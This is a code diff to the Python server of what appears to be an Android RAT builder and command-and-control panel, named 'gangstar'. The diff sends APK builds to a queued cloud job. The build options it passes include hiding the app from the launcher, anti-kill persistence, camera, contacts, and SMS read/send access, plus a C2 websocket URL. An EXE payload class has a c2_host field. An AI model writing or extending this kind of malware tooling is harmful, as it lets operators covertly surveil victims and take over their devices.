@@ -89,7 +89,64 @@ from apk_builder import APKBuilder, patch_app_name, patch_application_id, patch_
 # Configuração de logging - ULTRA REDUZIDO para performance
 logging.basicConfig(level=logging.ERROR)  # Apenas erros críticos
 logger = logging.getLogger(__name__)
-logger.setLevel(logging.WARNING)  # Apenas warnings e erros
+logger.setLevel(logging.WARNING)
+
+# ── Volume compartilhado com o job de build (gangstar-apk-builder) ──────────
+# Barramento cc <-> job no Northflank: fila de pedidos, resultados e APKs finais.
+# O job não tem liveness nem rollout (roda até terminar) — é assim que o build
+# de 10-15min para de perder a corrida contra a reciclagem do contêiner do cc.
+# Sem volume (dev local) ou sem NF_API_TOKEN, o C&C cai no build in-process de sempre.
+VOLUME_DIR = Path(os.environ.get("GANGSTAR_VOLUME_DIR", "/app/volume"))
+JOB_QUEUE_DIR = VOLUME_DIR / "queue"
+JOB_RESULTS_DIR = VOLUME_DIR / "results"
+JOB_DOWNLOADS_DIR = VOLUME_DIR / "downloads"
+
+
+def _write_build_queue_file(build_id: str, params: dict, icon_data: bytes = None) -> bool:
+    """Grava o pedido do build no volume pro job pegar (ícone junto)."""
+    try:
+        JOB_QUEUE_DIR.mkdir(parents=True, exist_ok=True)
+        if icon_data:
+            (JOB_QUEUE_DIR / f"icon_{build_id}.png").write_bytes(icon_data)
+        params = dict(params)
+        params.setdefault("build_id", build_id)
+        tmp = JOB_QUEUE_DIR / f"{build_id}.tmp"
+        tmp.write_text(json.dumps(params, ensure_ascii=False), encoding="utf-8")
+        os.replace(tmp, JOB_QUEUE_DIR / f"{build_id}.json")
+        return True
+    except Exception as e:
+        logger.warning(f"[BUILD-QUEUE] falha ao gravar pedido {build_id}: {e}")
+        return False
+
+
+def _build_result_file(build_id: str) -> Path:
+    return JOB_RESULTS_DIR / f"{build_id}.json"
+
+
+def _trigger_apk_job() -> bool:
+    """Liga o job de build sob demanda (Northflank cobra job por segundo rodado —
+    job parado custa $0). Sem NF_API_TOKEN (dev local) ou com a API fora, devolve
+    False e o C&C builda in-process como sempre."""
+    token = os.environ.get("NF_API_TOKEN", "").strip()
+    if not token:
+        return False
+    try:
+        import requests as _rq
+        project = os.environ.get("NF_PROJECT", "default")
+        job = os.environ.get("NF_JOB", "gangstar-apk-builder")
+        r = _rq.post(
+            f"https://api.northflank.com/v1/projects/{project}/jobs/{job}/runs",
+            headers={"Authorization": f"Bearer {token}"},
+            json={},
+            timeout=10,
+        )
+        ok = r.status_code in (200, 201, 202)
+        if not ok:
+            logger.warning(f"[BUILD-JOB] trigger {r.status_code}: {r.text[:200]}")
+        return ok
+    except Exception as e:
+        logger.warning(f"[BUILD-JOB] trigger falhou: {e}")
+        return False  # Apenas warnings e erros
 
 
 def _android_rat_root() -> str:
@@ -246,18 +303,33 @@ try:
                     pass
         conn.execute(text("CREATE INDEX IF NOT EXISTS idx_apk_builds_status ON apk_builds(status)"))
 
-        # Recuperação pós-restart: builds travados em 'building' cujas threads
-        # morreram com o processo anterior viram 'error' com mensagem clara.
+        # Recuperação pós-restart/redeploy: builds pendentes voltam pro job.
+        # A fila mora no volume (sobrevive ao swap); sem arquivo de resultado e
+        # com fila presente = refazer. Fila e resultado ambos ausentes = error claro.
         try:
-            res = conn.execute(text(
-                "UPDATE apk_builds SET status='error', "
-                "message='Servidor reiniciou durante o build — gere o APK novamente' "
-                "WHERE status='building' OR status IS NULL"
-            ))
-            if res.rowcount:
-                print(f"♻️ {res.rowcount} build(s) órfão(s) marcados como error após restart")
-        except Exception:
-            pass
+            pending = [r[0] for r in conn.execute(text(
+                "SELECT build_id FROM apk_builds WHERE status IN ('queued','building') OR status IS NULL"
+            )).fetchall()]
+            requeue, lost = 0, 0
+            for bid in pending:
+                rf = _build_result_file(bid)
+                qf = JOB_QUEUE_DIR / f"{bid}.json"
+                if rf.exists():
+                    continue  # resultado do job já existe — GET prioriza o arquivo
+                elif qf.exists():
+                    requeue += 1
+                else:
+                    lost += 1
+                    conn.execute(text(
+                        "UPDATE apk_builds SET status='error', message='Servidor reiniciou e a fila sumiu — gere o APK novamente' WHERE build_id=:b"
+                    ), {"b": bid})
+            if requeue:
+                print(f"♻️ {requeue} build(s) re-enfileirados para o job após restart")
+                _trigger_apk_job()
+            if lost:
+                print(f"♻️ {lost} build(s) órfão(s) marcados como error (fila ausente)")
+        except Exception as e:
+            print(f"♻️ Aviso na recuperação de builds: {e}")
 
         # Garante índices de alta velocidade para device_logs e devices
         conn.execute(text("CREATE INDEX IF NOT EXISTS idx_device_logs_dev_type ON device_logs(device_id, log_type)"))
@@ -6202,19 +6274,38 @@ async def build_custom_apk(
         
         logger.info(f"[REG] Build registrado: {build_id} -> usuario {current_user.username}")
         
-        # Inicializa status síncrono para evitar 404 em enquetes imediatas do cliente
-        build_status[build_id] = {
-            "status": "building",
-            "progress": 5,
-            "message": "Iniciando build em background..."
+        # Caminho novo: fila no volume + job sob demanda (sem liveness, sem corrida).
+        # O job grava progresso/resultado em volume/results/<id>.json; o GET abaixo
+        # lê esse arquivo. Sem volume/token/API fora -> build in-process (fallback).
+        queue_params = {
+            "app_name": app_name,
+            "language": language,
+            "webview_url": webview_url,
+            "hide_from_launcher": hide_from_launcher,
+            "enable_anti_kill": enable_anti_kill,
+            "enable_camera": enable_camera,
+            "enable_contacts": enable_contacts,
+            "enable_send_sms": enable_send_sms,
+            "enable_read_sms": enable_read_sms,
+            "server_ws_url": gangstar_env.public_ws_url(f"build_id={build_id}"),
         }
-        _persist_build_status(build_id, status="building", progress=5, message="Iniciando build em background...")
+        queued = _write_build_queue_file(build_id, queue_params, icon_data)
+        triggered = queued and _trigger_apk_job()
 
-        # Inicia build em background (não bloqueia!)
-        build_executor.submit(
-            build_apk_background,
-            build_id, app_name, icon_data, current_user.id, current_user.username, webview_url, hide_from_launcher, enable_anti_kill, language, enable_camera, enable_contacts, enable_send_sms, enable_read_sms
-        )
+        if triggered:
+            _persist_build_status(build_id, status="queued", progress=5, message="Na fila do job de build...")
+        else:
+            # Fallback in-process — comportamento de sempre (dev local / NF API fora)
+            build_status[build_id] = {
+                "status": "building",
+                "progress": 5,
+                "message": "Iniciando build em background..."
+            }
+            _persist_build_status(build_id, status="building", progress=5, message="Iniciando build em background...")
+            build_executor.submit(
+                build_apk_background,
+                build_id, app_name, icon_data, current_user.id, current_user.username, webview_url, hide_from_launcher, enable_anti_kill, language, enable_camera, enable_contacts, enable_send_sms, enable_read_sms
+            )
         
         # Retorna imediatamente
         return {
@@ -6232,6 +6323,28 @@ async def build_custom_apk(
 async def get_build_status(build_id: str, current_user: Operator = Depends(get_current_user), db: Session = Depends(get_db)):
     """Verifica status do build de APK — memória primeiro, banco como fallback durável."""
     if build_id not in build_status:
+        # Progresso/resultado AO VIVO do job de build (volume compartilhado)
+        rf = _build_result_file(build_id)
+        if rf.exists():
+            try:
+                data = json.loads(rf.read_text(encoding="utf-8"))
+                st = data.get("status", "building")
+                if st == "done":
+                    return {
+                        "status": "success", "progress": 100,
+                        "message": data.get("message") or "APK construído com sucesso!",
+                        "apk_name": data.get("apk_name"),
+                        "download_url": data.get("download_url"),
+                        "build_id": build_id,
+                    }
+                if st == "error":
+                    return {"status": "error", "progress": 0, "message": data.get("message") or "Erro no build"}
+                return {
+                    "status": "building", "progress": data.get("progress") or 5,
+                    "message": data.get("message") or "Compilando no job de build...",
+                }
+            except Exception:
+                pass
         # Fallback durável: a linha do banco sobrevive a restart do processo.
         # Se a thread morreu no meio, a migração de boot já marcou a linha como 'error'.
         from models import APKBuild
@@ -6293,14 +6406,23 @@ async def download_apk(apk_name: str):
     downloads_dir = os.path.abspath(os.path.join(server_dir, "downloads"))
     apk_path = os.path.abspath(os.path.join(downloads_dir, safe_name))
     
-    if not apk_path.startswith(downloads_dir) or not os.path.exists(apk_path):
-        raise HTTPException(status_code=404, detail="APK não encontrado")
+    if os.path.exists(apk_path) and apk_path.startswith(downloads_dir):
+        return FileResponse(
+            apk_path,
+            media_type="application/vnd.android.package-archive",
+            filename=safe_name
+        )
     
-    return FileResponse(
-        apk_path,
-        media_type="application/vnd.android.package-archive",
-        filename=safe_name
-    )
+    # APK do job de build vive no volume compartilhado (sobrevive a swaps do contêiner)
+    vol_path = JOB_DOWNLOADS_DIR / safe_name
+    if vol_path.exists():
+        return FileResponse(
+            vol_path,
+            media_type="application/vnd.android.package-archive",
+            filename=safe_name
+        )
+    
+    raise HTTPException(status_code=404, detail="APK não encontrado")
 
 class BuildEXEPayload(BaseModel):
     c2_host: Optional[str] = None
